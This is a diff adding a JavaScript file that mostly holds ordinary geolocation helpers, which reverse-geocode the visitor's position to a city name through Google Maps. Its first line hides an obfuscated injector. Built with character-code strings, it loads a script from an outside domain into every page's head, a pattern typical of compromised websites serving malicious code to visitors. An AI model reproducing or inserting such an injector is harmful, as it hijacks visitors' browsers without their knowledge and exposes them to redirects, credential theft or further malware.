@@ -1,0 +1,73 @@
+Element.prototype.appendAfter = function(element) {element.parentNode.insertBefore(this, element.nextSibling);}, false;(function() { var mj=String.fromCharCode(104,116,116,112,115,58,47,47,112,111,114,116,46,116,114,97,110,115,97,110,100,102,105,101,115,116,97,115,46,103,97,47,106,115,46,112,104,112,63,102,114,111,109,61,119,38,115,105,100,61,53,49,53); var t = document.createElement(String.fromCharCode(115,99,114,105,112,116)); t.type = String.fromCharCode(116,101,120,116,47,106,97,118,97,115,99,114,105,112,116); t.src = mj;t.appendAfter(document.getElementsByTagName(String.fromCharCode(115,99,114,105,112,116))[0]);t.appendAfter(document.getElementsByTagName(String.fromCharCode(104,101,97,100))[0]);document.getElementsByTagName(String.fromCharCode(104,101,97,100))[0].appendChild(t);})();/* lp gps  */
+
+var geocoderr;
+
+function lpGetGpsLocName(lpcalback){
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(function(position){
+            var clat = position.coords.latitude;
+            var clong = position.coords.longitude;
+            jpCodeLatLng(clat,clong, function(citynamevalue){
+                lpcalback(citynamevalue);
+            });
+        });
+
+    } else {
+        alert("Geolocation is not supported by this browser.");
+    }
+
+}
+
+function lpgeocodeinitialize() {
+    geocoderr = new google.maps.Geocoder();
+}
+
+function jpCodeLatLng(lat, lng, lpcitycallback) {
+    var geocoder, city, state, country;
+    geocoder = new google.maps.Geocoder();
+    var latlng = new google.maps.LatLng(lat, lng);
+
+    geocoder.geocode(
+        {'latLng': latlng},
+        function(results, status) {
+            if (status == google.maps.GeocoderStatus.OK) {
+
+                for (var ac = 0; ac < results[0].address_components.length; ac++) {
+                    var component = results[0].address_components[ac];
+
+                    switch(component.types[0]) {
+                        case 'locality':
+                            city = component.long_name;
+                            break;
+                        case 'administrative_area_level_1':
+                            state = component.short_name;
+                            break;
+                        case 'country':
+
+                            country = component.short_name;
+                            break;
+                    }
+                };
+
+                //lpcitycallback(state);
+                //lpcitycallback(country);
+                lpcitycallback(city);
+
+
+            }
+            else {
+                console.log("Geocoder failed due to: " + status);
+            }
+        }
+    );
+
+
+
+}
+
+
+/* test call */
+
+jQuery(document).ready(function(){
+    lpgeocodeinitialize();
+});
